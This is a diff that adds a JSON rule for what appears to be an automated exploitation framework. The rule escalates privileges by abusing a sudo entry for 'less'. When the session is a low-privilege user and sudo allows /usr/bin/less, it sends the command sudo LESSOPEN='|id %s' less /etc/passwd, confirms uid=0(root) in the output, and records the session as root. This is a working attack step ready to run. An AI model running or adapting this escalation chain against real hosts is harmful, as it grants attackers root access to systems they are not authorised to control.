@@ -1,0 +1,55 @@
+{
+  "id": "DD-ESC-SUDO-LESS-001",
+  "name": "sudo less yields a root identity",
+  "phase": "escalate",
+  "severity": "high",
+  "tags": [
+    "privesc",
+    "sudo",
+    "gtfobins",
+    "less"
+  ],
+  "oracle": "stdout contains uid=0(root) after the sudo payload",
+  "references": [
+    "https://gtfobins.github.io/gtfobins/less/"
+  ],
+  "when": {
+    "all": [
+      {
+        "fact": "session.privilege",
+        "op": "eq",
+        "value": "user"
+      },
+      {
+        "fact": "host.sudo",
+        "op": "contains",
+        "value": "/usr/bin/less"
+      }
+    ]
+  },
+  "actions": [
+    {
+      "instrument": "dd-http-privesc",
+      "kind": "privesc",
+      "target": "{session.host}",
+      "params": {
+        "path": "{session.path}",
+        "command": "sudo LESSOPEN='|id %s' less /etc/passwd",
+        "timeout": 10
+      }
+    }
+  ],
+  "extract": [
+    {
+      "name": "root",
+      "from": "stdout",
+      "regex": "uid=0\\(root\\)"
+    }
+  ],
+  "emit": {
+    "session": {
+      "privilege": "root"
+    }
+  },
+  "node": "privesc"
+}
